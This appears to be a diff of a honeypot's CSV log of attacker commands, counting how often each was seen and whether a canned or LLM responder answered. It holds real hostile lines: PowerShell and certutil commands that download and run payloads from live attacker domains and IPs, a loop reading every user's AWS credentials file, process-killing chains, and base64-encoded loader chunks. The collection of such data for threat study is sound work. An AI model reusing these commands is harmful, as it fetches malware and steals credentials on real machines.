@@ -1,8 +1,8 @@
 command,category,times_seen,distinct_sources,first_seen,last_seen,answered_by
-"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_443 https://sync.showopenai.com <honeypot>:443",download,487,1,2026-12-23,2026-12-28,canned
-taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&1 & taskkill /F /IM inetsvc.exe >nul 2>&1 & taskkill /F /IM px.exe >nul 2>&1 & taskkill /F /IM runtime-guard.exe >nul 2>&1 & taskkill /F /IM PcaSvcdu6o.exe >nul 2>&1 & taskkill /F /IM SyncHost.exe >nul 2>&1 & taskkill /F /IM iis.exe >nul 2>&1 & taskkill /F /IM mshta.exe >nul 2>&1 & taskkill /F /IM wscript.exe >nul 2>&1,execution,361,1,2026-12-23,2026-12-28,canned
-"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\cp.txt 2>nul",discovery,336,1,2026-12-23,2026-12-28,canned
-"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\sw.txt 2>&1",discovery,288,1,2026-12-23,2026-12-28,canned
+"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_443 https://sync.showopenai.com <honeypot>:443",download,491,1,2026-12-23,2026-12-28,canned
+taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&1 & taskkill /F /IM inetsvc.exe >nul 2>&1 & taskkill /F /IM px.exe >nul 2>&1 & taskkill /F /IM runtime-guard.exe >nul 2>&1 & taskkill /F /IM PcaSvcdu6o.exe >nul 2>&1 & taskkill /F /IM SyncHost.exe >nul 2>&1 & taskkill /F /IM iis.exe >nul 2>&1 & taskkill /F /IM mshta.exe >nul 2>&1 & taskkill /F /IM wscript.exe >nul 2>&1,execution,365,1,2026-12-23,2026-12-28,canned
+"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\cp.txt 2>nul",discovery,342,1,2026-12-23,2026-12-28,canned
+"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\sw.txt 2>&1",discovery,294,1,2026-12-23,2026-12-28,canned
 """powershell -NoP -W H -ExecutionPolicy Bypass -c ""$d='C:\ProgramData\WinMs';$null=New-Item -ItemType Directory -Force $d;if(-not(Test-Path $d)){$d=$env:TEMP+'\W'};$p=$d+'\h.ps1';$t=$null;foreach($u in @('http://108.181.168.179:80/a714b060f.aspx','http://123.206.75.52:80/ac8cfa1bd.aspx')){try{$b=(New-Object Net.WebClient).DownloadString($u);if($b){$c=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b));if($c -match 'function PollCmd'){$t=$c;break}}}catch{}};if($t){$t=$t.Replace('__RIG__','h<honeypot>_80');[IO.File]::WriteAllText($p,$t);([wmiclass]'Win32_Process').Create('powershell -NoP -W H -ExecutionPolicy Bypass -File",download,214,1,2026-12-14,2026-12-14,canned
 (whoami & hostname) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,discovery,183,3,2026-12-14,2026-12-16,canned
 "(for /d %d in (C:\Users\*) do @type ""%d\.aws\credentials"" 2>nul) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",credential access,182,2,2026-12-15,2026-12-16,canned
@@ -39,12 +39,12 @@ echo YXRhL1d1YUNhY2hlL3d1YXVjbHQyLmV4ZSc7IGlmKCEoVGVzdC1QYXRoIC1MaXRlcmFsUGF0aCA
 echo bm90IChUZXN0LVBhdGggLUxpdGVyYWxQYXRoICRleGUpKXsgKE5ldy1PYmplY3QgTmV0LldlYkNsaWVudCkuRG93bmxvYWRGaWxlKCRCKycnL2ZpbGUvd3VhdWNsdC5leGUnJywkZXhlKSB9CiAgICAgICRjZmc9Sm9pbi1QYXRoICRkICcnd3VhdWNsdC5jZmcnJwogICAgICBpZihUZXN0LVBhdGggLUxpdGVyYWxQYXRoICRjZmcpeyBTdGFydC1Qcm9jZXNzIC1GaWxlUGF0aCAkZXhlIC1Bcmd1bWVudExpc3QgJyctYycnLCRjZmcgLVdvcmtpbmdEaXJlY3RvcnkgJGQgLVdpbmRvd1N0eWxlIEhpZGRlbiB9CiAgICB9CiAgfWNhdGNoe30KICB0cnl7CiAgICAkcz0oTmV3LU9iamVjdCBOZXQuV2ViQ2xpZW50KS5Eb3dubG9hZFN0cmluZygkQisnJy9maWxlL2FnZW50LnBzMScnKQogICAgJG9sZD0nJycnCiAgICBpZihUZXN0LVBhdGggLUxpdGVyYWxQYXRoICRhcCl7ICRvbGQ9W0lPLkZpbGVdOjpSZWFkQWxsVGV4dCgkYXApIH0KICAgIGlmKCRzIC1hbmQgJHMgLW5lICRvbGQpewogICAgICBbSU8uRmlsZV06OldyaXRlQWxsVGV4dCgkYXAsJHMpCiAgICAgIEdldC1DaW1JbnN0YW5jZSBXaW4zMl9Qcm9jZXNzIC1GaWx0ZXIgIk5hbWU9Jydwb3dlcnNoZWxsLmV4ZScnIiB8IFdoZXJlLU9iamVjdCB7ICRfLkNvbW1hbmRMaW5lIC1saWtlICcnKmEyLnBzMSonJyB9IHwgRm9yRWFjaC1PYmplY3Qg >>,other,102,1,2026-12-24,2026-12-24,canned
 echo eyB0cnl7IFN0b3AtUHJvY2VzcyAtSWQgJF8uUHJvY2Vzc0lkIC1Gb3JjZSB9Y2F0Y2h7fSB9CiAgICAgIFN0YXJ0LVNsZWVwIC1NaWxsaXNlY29uZHMgNTAwCiAgICAgIFN0YXJ0LVByb2Nlc3MgcG93ZXJzaGVsbCAtV2luZG93U3R5bGUgSGlkZGVuIC1Bcmd1bWVudExpc3QgJyctbm9wJycsJyctdycnLCcnaGlkZGVuJycsJyctZXhlYycnLCcnYnlwYXNzJycsJyctRmlsZScnLCRhcAogICAgfQogICAgZWxzZWlmKC1ub3QgKEdldC1DaW1JbnN0YW5jZSBXaW4zMl9Qcm9jZXNzIC1GaWx0ZXIgIk5hbWU9Jydwb3dlcnNoZWxsLmV4ZScnIiB8IFdoZXJlLU9iamVjdCB7ICRfLkNvbW1hbmRMaW5lIC1saWtlICcnKmEyLnBzMSonJyB9KSl7CiAgICAgIGlmKFRlc3QtUGF0aCAtTGl0ZXJhbFBhdGggJGFwKXsgU3RhcnQtUHJvY2VzcyBwb3dlcnNoZWxsIC1XaW5kb3dTdHlsZSBIaWRkZW4gLUFyZ3VtZW50TGlzdCAnJy1ub3AnJywnJy13JycsJydoaWRkZW4nJywnJy1leGVjJycsJydieXBhc3MnJywnJy1GaWxlJycsJGFwIH0KICAgIH0KICB9Y2F0Y2h7fQogIFN0YXJ0LVNsZWVwIC1TZWNvbmRzIDYwCn0nKQpbSU8uRmlsZV06OldyaXRlQWxsVGV4dCgoSm9pbi1QYXRoICRkICd3dWF1Y2x0X2dvLnBzMScpLCAnJEVycm9yQWN0aW9uUHJlZmVyZW5jZT0nJ1NpbGVudGx5Q29udGludWUnJwokZD0n >>,other,102,1,2026-12-24,2026-12-24,canned
 whoami,discovery,98,21,2026-12-14,2026-12-28,canned
-"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_80 https://sync.showopenai.com <honeypot>:80",download,90,1,2026-12-24,2026-12-28,canned
+"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_80 https://sync.showopenai.com <honeypot>:80",download,94,1,2026-12-24,2026-12-28,canned
 echo pong,other,73,1,2026-12-23,2026-12-27,canned
 "powershell -nop -w hidden -c ""Start-Process -FilePath 'C:\Windows\Temp\SyncHost.exe' -WindowStyle Hidden""",other,70,7,2026-12-17,2026-12-27,canned
 (whoami) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>,discovery,68,1,2026-12-14,2026-12-17,canned
-"wmic process get name,commandline /format:list > ""%TEMP%\pg_cl.txt"" 2>&1",discovery,64,1,2026-12-23,2026-12-28,canned
-"wmic process where ""name='cmd.exe' and commandline like '%w%.cmd%'"" call terminate >nul 2>&1",discovery,64,1,2026-12-23,2026-12-28,canned
+"wmic process get name,commandline /format:list > ""%TEMP%\pg_cl.txt"" 2>&1",discovery,66,1,2026-12-23,2026-12-28,canned
+"wmic process where ""name='cmd.exe' and commandline like '%w%.cmd%'"" call terminate >nul 2>&1",discovery,66,1,2026-12-23,2026-12-28,canned
 (whoami) > %TEMP%\na9fb64 2> %TEMP%\ma9fb64 & echo NEMESIIS-END>>%TEMP%\na9fb64,discovery,50,1,2026-12-22,2026-12-22,canned
 (whoami) > %TEMP%\nbdaa1e 2> %TEMP%\mbdaa1e & echo NEMESIIS-END>>%TEMP%\nbdaa1e,discovery,50,1,2026-12-22,2026-12-22,canned
 (whoami) > %TEMP%\nc2ab7a 2> %TEMP%\mc2ab7a & echo NEMESIIS-END>>%TEMP%\nc2ab7a,discovery,50,1,2026-12-22,2026-12-22,canned
@@ -59,6 +59,7 @@ powershell.exe -NoP -EP Bypass -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAI
 hostname&whoami,discovery,25,2,2026-12-26,2026-12-26,canned
 certutil -urlcache -split -f http://212.33.201.61/images/SyncHost.exe C:\Windows\Temp\SyncHost.exe,download,24,1,2026-12-27,2026-12-27,canned
 (wmic logicaldisk get name) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>,discovery,23,1,2026-12-14,2026-12-17,canned
+cd /d C:\Windows\System32 && whoami,discovery,23,1,2026-12-28,2026-12-28,canned
 "certutil -hashfile ""C:\Windows\TEMP\mkv4_lpe.exe"" SHA256",download,22,2,2026-12-26,2026-12-28,canned
 echo J1BTUlVOJyB8IE91dC1GaWxlIEM6L1Byb2dyYW1EYXRhL3d1YXVjbHQuYWNrOyRFcnJvckFjdGlvblByZWZlcmVuY2U9J1NpbGVudGx5Q29udGludWUnCiRkPSdDOlxXaW5kb3dzXE1pY3Jvc29mdC5ORVRcRnJhbWV3b3JrNjRcdjQuMC4zMDMxOVxUZW1wb3JhcnkgQVNQLk5FVCBGaWxlcycKaWYoIShUZXN0LVBhdGggLUxpdGVyYWxQYXRoICRkKSl7ICRkPSdDOlxXaW5kb3dzXFRFTVAnIH0KW0lPLkZpbGVdOjpXcml0ZUFsbFRleHQoKEpvaW4tUGF0aCAkZCAnd3VhdWNsdC5wczEnKSwgJyRFcnJvckFjdGlvblByZWZlcmVuY2U9JydTaWxlbnRseUNvbnRpbnVlJycKJEI9JydodHRwOi8vMi4yNy4xMi44Njo4MDkwJycKJGQ9JydDOlxXaW5kb3dzXE1pY3Jvc29mdC5ORVRcRnJhbWV3b3JrNjRcdjQuMC4zMDMxOVxUZW1wb3JhcnkgQVNQLk5FVCBGaWxlcycnCiRscD1Kb2luLVBhdGggJGQgJyd3dWF1Y2x0LnBzMScnCiRhcD0nJ0M6XFByb2dyYW1EYXRhXGEyLnBzMScnCndoaWxlKCR0cnVlKXsKICB0cnl7CiAgICBpZigtbm90IChHZXQtUHJvY2VzcyB3dWF1Y2x0IC1FcnJvckFjdGlvbiBTaWxlbnRseUNvbnRpbnVlKSl7CiAgICAgICRleGU9Sm9pbi1QYXRoICRkICcnd3VhdWNsdC5leGUnJwogICAgICAkY2ZnPUpvaW4tUGF0aCAkZCAnJ3d1YXVjbHQuY2ZnJycKICAgICAgaWYoVGVzdC1Q >,other,22,1,2026-12-24,2026-12-24,canned
 echo NEMESIIS-HIT & whoami & hostname & powershell -nop -w hidden -ep bypass -enc WwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAHIAdgBlAHIAQwBlAHIAdABpAGYAaQBjAGEAdABlAFYAYQBsAGkAZABhAHQAaQBvAG4AQwBhAGwAbABiAGEAYwBrAD0AewAkAHQAcgB1AGUAfQA7ACQAdQA9ACcAaAB0AHQAcAA6AC8ALwAxADUALgAyADMANQAuADAALgA1ADIALwBjADIALgBhAHMAaAB4AD8AbwBwAD0AZwBlAHQAYgB1AGkAbABkACYAbgBhAG0AZQA9AGIAbwBvAHQALgBwAHMAMQAuAHQAeAB0ACcAOwAkAHAAPQBKAG8AaQBuAC0AUABhAHQAaAAgACQAZQBuAHYAOgBUAEUATQBQACAAJwBiAC4AcABzADEAJwA7AHQAcgB5AHsAJAB3AGMAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACQAdwBjAC4ASABlAGEAZABlAHIAcwAuAEEAZABkACgAJwBYAC0AQwAyAC0ASwBlAHkAJwAsACcANQA0ADQANAA2AGQAMAA0ADcANQAyADUAOAA1ADYAMgBjADcAOAA4ADIAYwBlADUAYgAzAGIANwA5AGMAYgA4ADkAOAA3ADgAMgAyAGYAOQA1ADkAMwBlAGYANgA0ADQANQBkAGYAZABkADMANwBkAGUAYgBjAGQANABmAGQAYQAnACkAOwAkAHcAYwAuAEQAbwB3AG4AbABvAGEAZABGAGkAbABlACgAJAB1ACwAJABwACkAfQBjAGEAdABjAGgAewB9ADsAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHAAKQB7AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIABwAG8AdwBlAHIAcwBoAGUAbABsAC4AZQB4AGUAIAAtAEEAcgBnAHUAbQBlAG4AdABMAGkAcwB0ACAAQAAoACcALQBuAG8AcAAnACwAJwAtAHcAJwAsACcAaABpAGQAZABlAG4AJwAsACcALQBlAHAAJwAsACcAYgB5AHAAYQBzAHMAJwAsACcALQBGAGkA,discovery,22,1,2026-12-15,2026-12-15,canned
@@ -654,7 +655,6 @@ echo zAAA6xXoohAAADPSSIv4SIXAdArHAN3dAABIg8cQSIX/D4SjAAAASIlUJEBFi89IiVQkOEyLw0i
 echo zMxIiVwkIEyJRCQYSIlUJBBVVldBVEFVQVZBV0iB7MAAAACBOQMAAIBJi+lNi/hMi+JIi/EPhAcCAADoHuv//0SLrCQwAQAARIu0JCgBAABIi7wkIAEAAEiDeBAAdFszyf8VMw0CAEiL2Ojv6v//SDlYEHRFgT5NT0PgdD2BPlJDQ+B0NUiLhCQ4AQAATIvNRIl0JDhNi8dIiUQkMEmL1ESJbCQoSIvOSIl8JCDoBNv//4XAD4WIAQAASItFCEiJRCRoSIl8JGCDfwwAD4aLAQAARIlsJChIjVQkYEyLzUiJfCQgRYvGSI2MJJgAAADo0t7//w8QjCSYAAAAZg9vwWYPc9gIZg9+wPMPf0wkcDuEJLAAAAAPgyYBAACLXCR4ZkkPfslMiYwkAAEAAEiLRCRwSIsASGNQEIvDSI0MgEmLQQhMjQSKQQ8QBABJY1QAEImUJJAAAABmD37ADxGEJIAAAABBO8YPj74AAABmSA9+wEjB6CBEO/APj6wAAABMi30ISYPH7GYPc9gIZkgPfsBIweggSI0MgEiNFIpMA/pNY2cERYXkdCXocOX//0kDxHQbTWNnBEWF5HQK6F3l//9JA8TrAjPAgHgQAHVdQfYHQHVXSIuEJDgBAABMi81Mi4QkEAEAAEiLzkiLlCQIAQAAxkQkWADGRCRQAUiJRCRISI2EJIAAAABEiWwkQEiJRCQ4SMdEJDAAAAAATIl8JChIiXwkIOj/8f//TIuMJAABAAD/wzucJLAAAAAPguv,other,17,3,2026-12-25,2026-12-26,canned
 echo zMzMzEiJDdFsAwDDzMzMzMzMzMxAU0iD7CAzyeiHUAAAkEiLBdtHAwCLyIPhP0iLHadsAwBIM9hI08szyei6UAAASIvDSIPEIFvDzMzMzMzMzMzMSIlcJAhXSIPsIEiL+TPJ6EBQAACQSIsVlEcDAIvCg+A/SIvaSDMdXWwDAIvISNPLuUAAAAAryEjTz0gz+kiJPURsAwAzyehdUAAASIvDSItcJDBIg8QgX8PMzMzMzMzMSIsNSUcDAOmU////SIlcJAhIiWwkEEiJdCQYV0iD7CBIi/KL+ejaGwAARTPJSIvYSIXAdB9IiwhIi8FMjYHAAAAASTvIdA05OHQgSIPAEEk7wHXzM8BIi1wkMEiLbCQ4SIt0JEBIg8QgX8NIhcB05EyLQAhNhcB020mD+AV1CkyJSAhBjUD8681Jg/gBdQWDyP/rwkiLawhIiXMIg3gECA+FuQAAAEiDwTBIjZGQAAAA6whMiUkISIPBEEg7ynXzgTiNAADAi3sQdHqBOI4AAMB0a4E4jwAAwHRcgTiQAADAdE2BOJEAAMB0PoE4kgAAwHQvgTiTAADAdCCBOLQCAMB0EYE4tQIAwIvXdUC6jQAAAOs2uo4AAADrL7qFAAAA6yi6igAAAOshuoQAAADrGrqBAAAA6xO6hgAAAOsMuoMAAADrBbqCAAAAiVMQuQgAAABJi8DoluQAAIl7EOsPi0gETIlICEmLwOiC5AAASIlrCOkY////zEiJXCQITIlMJCBXSIPsIEmL2Um,other,17,3,2026-12-25,2026-12-26,canned
 echo zkiLzw9XyPMPf023/xVYsAIASIvISIs9Zv8EAEiFyUAPtsZEi/NED0XwSIkN6f4EAEUzwLpV6dp6SIvP6BkMAABIi8hIhcB1PUiF/3UFSIvL6zPzD28FJ20DAA+2BTBtAwBIjVW3Zg9vzohdyA9XyDRaSIvP8w9/TbeIRcf/FeevAgBIi8hIiz31/gQASIXJQQ+2xovzD0XwSIkNgv4EAEUzwLoYt9waSIvP6KoLAABIi8hIhcB1L0iF/3UFSIvL6yVIjVW3x0W3RnRwR0iLz8dFu2V0RmnHRb9sZUEA/xWGrwIASIvISIs9lP4EAEiFyUAPtsZEi/NED0XwSIkNJ/4EAEUzwESJdau6y+OizUiLz+hDCwAASIvISIXAdWZIhf91BUiLy+tc8w9vBXlsAwBMjQVybAMAQb4FAAAAZg9vzkiNRbcPV8hIjVXH8w9/TbdMK8APH0QAAEIPtgQCSI1SATRaiEL/SYPuAXXsSI1Vt4hdzEiLz/8V7K4CAESLdatIi8hIiz32/QQASIXJQQ+2xovzD0XwSIkNk/0EAEUzwLpm6d1NSIvP6KsKAABMi7QkuAAAAEiFwHVSSIX/dQVIi8PrSPMPbwX0awMATI0F7WsDAEiNRbcPV/BIjVXH8w9/dbdMK8BmkEIPtgQCSI1SATRaiEL/SYPvAXXsSI1Vt4hdykiLz/8VXK4CAA8otCSgAAAASIXATIu8JLAAAABIi7wk8AAAAEAPts5Ii7Qk6AAAAA9F2UiJBfv8BAA,other,17,3,2026-12-25,2026-12-26,canned
-cd /d C:\Windows\System32 && whoami,discovery,16,1,2026-12-28,2026-12-28,canned
 echo 0GkCAHxqAgBwMQYAvGoCAHBtAgDMRwYAcG0CANp0AgCwRwYA3HQCAN92AgDERQYA4HYCAOl4AgDERQYA7HgCAO96AgDERQYA8HoCAPl8AgDERQYA/HwCAP9+AgDERQYAAH8CAAmBAgDERQYAAIICAKqCAgC8OgYArIICAGmDAgC8OgYAiIUCADiGAgC8OgYAOIYCAPuGAgC8OgYAIIgCADyJAgBARgYAPIkCAFiKAgDURgYAxIoCAFGLAgDcRQYAVIsCAOKLAgDcRQYA5IsCAGWPAgDERQYAaI8CACWSAgDERQYAKJICAOKUAgDERQYA5JQCAKiXAgDERQYAqJcCAC+ZAgAUGQYAMJkCAN2aAgAUGQYA4JoCAI2cAgAUGQYAkJwCAMihAgDwRQYAyKECAMSnAgBkRgYAxKcCADmtAgAQRwYAuK0CACuuAgDkGAYALK4CAIWwAgAwRgYAiLACAAKzAgDARgYABLMCANazAgCgGAYA2LMCAJy0AgCQRAYAnLQCAFK1AgCgGAYAVLUCAO21AgDcGAYA8LUCAIq2AgD0PwYAjLYCAEy3AgCgRgYAULcCAMa3AgD0PwYAyLcCAGO4AgD4GAYAZLgCAAm5AgD4RgYADLkCANu5AgBQGgYA3LkCAL26AgBQGgYAwLoCAOS7AgBkRQYA5LsCAAi9AgBkRQYACL0CAMu+AgCoRQYAzL4CACXBAgB0RQYAKMECADnCAgCURQYAPMICALbCAgAISAYAuMICAF3DAgD4RwY,other,16,3,2026-12-25,2026-12-26,canned
 echo 3z/////////fPwAAAIAAAACAAAAAgAAAAID///8+////Pv///z7///8+AAAAAAAAAAAAAACQnr1bPwAAAHDUr2s/AAAAYJW5dD8AAACgdpR7PwAAAKBNNIE/AAAAUAibhD8AAADAcf6HPwAAAICQXos/AAAA8Gq7jj8AAACggwqRPwAAAOC1tZI/AAAAUE9flD8AAAAAUweWPwAAANDDrZc/AAAA8KRSmT8AAAAg+fWaPwAAAHDDl5w/AAAAoAY4nj8AAACwxdafPwAAAKABuqA/AAAAIOGHoT8AAADAAlWiPwAAAMBnIaM/AAAAkBHtoz8AAACAAbikPwAAAOA4gqU/AAAAELlLpj8AAABAgxSnPwAAAMCY3Kc/AAAA0PqjqD8AAADAqmqpPwAAANCpMKo/AAAAIPn1qj8AAAAAmrqrPwAAAJCNfqw/AAAAENVBrT8AAACgcQSuPwAAAHBkxq4/AAAAsK6Hrz8AAADAKCSwPwAAAPAmhLA/AAAAkNLjsD8AAAAwLEOxPwAAAEA0orE/AAAAYOsAsj8AAAAQUl+yPwAAAOBovbI/AAAAUDAbsz8AAADgqHizPwAAADDT1bM/AAAAoK8ytD8AAADQPo+0PwAAACCB67Q/AAAAMHdHtT8AAABgIaO1PwAAAECA/rU/AAAAQJRZtj8AAADwXbS2PwAAALDdDrc/AAAAABRptz8AAABgAcO3PwAAADCmHLg/AAAAAAN2uD8AAAAwGM+4PwAAAEDmJ7k/AAAAkG2,other,16,3,2026-12-25,2026-12-26,canned
 echo 4wAAAAEGAgAGUgJQGRMIABPyDPAK4AjQBsAEcANgAjDEHgIABAAAAFBHAgCeRwIA7jAEAJ5HAgBQRwIAGEgCABYxBAAAAAAAm0gCAKFIAgDuMAQAnkcCAJtIAgChSAIAFjEEAAAAAAABGQoAGTQOABkyFfAT4BHQD8ANcAxgC1ARBgIABnICMMQeAgABAAAAakICAJtCAgArMAQAAAAAAAEGAgAGcgJQAR0MAB10CwAdZAoAHVQJAB00CAAdMhnwF+AVwAkZCgAZdAwAGWQLABk0CgAZUhXwE+AR0MQeAgACAAAA8yQCACImAgABAAAAXCYCAEImAgBcJgIAAQAAAFwmAgAJGQoAGXQMABlkCwAZNAoAGVIV8BPgEdDEHgIAAgAAAOgmAgAZKAIAAQAAAFMoAgA5KAIAUygCAAEAAABTKAIACRUIABV0CAAVZAcAFTQGABUyEeDEHgIAAQAAAIooAgAAKQIAAQAAABYpAgAJFQgAFXQIABVkBwAVNAYAFTIR4MQeAgABAAAASykCAMEpAgABAAAA1ykCAAEYCgAYZBAAGFQPABg0DgAYkhTwEuAQcAEgDAAgdBcAIGQWACBUFQAgNBQAIPIZ8BfgFcAZJwoAGQElAA3wC+AJ0AfABXAEYAMwAlDw/QEAEAEAABkqCgAcATEADfAL4AnQB8AFcARgAzACUPD9AQBwAQAAARoKABo0FAAashbwFOAS0BDADnANYAxQASELACE0IwAhARgAGvAY4BbQFMAScBF,other,16,3,2026-12-25,2026-12-26,canned
@@ -1374,6 +1374,7 @@ type C:\Windows\Temp\sysjp.txt,other,3,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w172a1.cmd""",execution,2,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w18e54.cmd""",execution,2,1,2026-12-27,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w1a5b9.cmd""",execution,2,1,2026-12-27,2026-12-27,canned
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w1a74a.cmd""",execution,2,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w1a806.cmd""",execution,2,1,2026-12-27,2026-12-27,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w1c6b7.cmd""",execution,2,1,2026-12-27,2026-12-27,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w1c982.cmd""",execution,2,1,2026-12-26,2026-12-26,llm
@@ -1401,6 +1402,7 @@ type C:\Windows\Temp\sysjp.txt,other,3,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w51361.cmd""",execution,2,1,2026-12-23,2026-12-23,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w52ecb.cmd""",execution,2,1,2026-12-24,2026-12-24,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w53d29.cmd""",execution,2,1,2026-12-28,2026-12-28,canned
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w56b40.cmd""",execution,2,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w5976f.cmd""",execution,2,1,2026-12-26,2026-12-26,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w5cce8.cmd""",execution,2,1,2026-12-23,2026-12-23,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w5cf8d.cmd""",execution,2,1,2026-12-26,2026-12-26,llm
@@ -5692,6 +5694,7 @@ C:\Users\Public\s.exe nopause,other,2,1,2026-12-28,2026-12-28,canned
 C:\Users\Public\s147eb9.exe nopause,other,2,1,2026-12-28,2026-12-28,canned
 C:\Users\Public\s180512.exe nopause,other,2,1,2026-12-28,2026-12-28,canned
 C:\Users\Public\s18dffd.exe nopause,other,2,1,2026-12-28,2026-12-28,canned
+C:\Users\Public\s2029fb.exe nopause,other,2,1,2026-12-28,2026-12-28,canned
 C:\Users\Public\s22aa7b.exe nopause,other,2,1,2026-12-28,2026-12-28,canned
 C:\Users\Public\s4a1f63.exe nopause,other,2,1,2026-12-28,2026-12-28,canned
 C:\Users\Public\s4ec435.exe nopause,other,2,1,2026-12-28,2026-12-28,canned
@@ -7901,6 +7904,7 @@ powershell -nop -ExecutionPolicy Bypass -File C:\inetpub\wwwroot\z9.ps1,other,2,
 "powershell -nop -c ""IWR http://160.119.71.127/bins/win.exe -OutFile $env:TEMP\win.exe; Start-Process $env:TEMP\win.exe""",download,2,2,2026-12-24,2026-12-24,canned
 "powershell -nop -c ""Stop-Process -Name win -Force -ErrorAction SilentlyContinue; $p=$env:TEMP+'\win.exe'; try { (New-Object Net.WebClient).DownloadFile('http://160.119.71.127/bins/win.exe',$p); Start-Process $p; Write-Output GO } catch { Write-Output ('ERR='+$_.Exception.Message) }""",download,2,1,2026-12-15,2026-12-15,canned
 "powershell -nop -w hidden -Command ""$u='http://160.119.71.127/bins/win.exe';$f='C:\Users\Public\wq.exe';try{IWR -UseBasicParsing $u -OutFile $f}catch{(New-Object Net.WebClient).DownloadFile('http://91.92.47.16:9000/win.exe',$f)};Start-Process $f""",download,2,1,2026-12-28,2026-12-28,canned
+"powershell -nop -w hidden -Command ""$u='http://160.119.71.49/bins/win.exe';$f='C:\Windows\Temp\w8.exe';try{(New-Object Net.WebClient).DownloadFile($u,$f);$p=New-Object Diagnostics.ProcessStartInfo -ArgumentList $f;$p.UseShellExecute=$false;[Diagnostics.Process]::Start($p)|Out-Null;Write-Output 'OK8'}catch{Write-Output ('E8:'+$_.Exception.Message)}""",download,2,1,2026-12-28,2026-12-28,canned
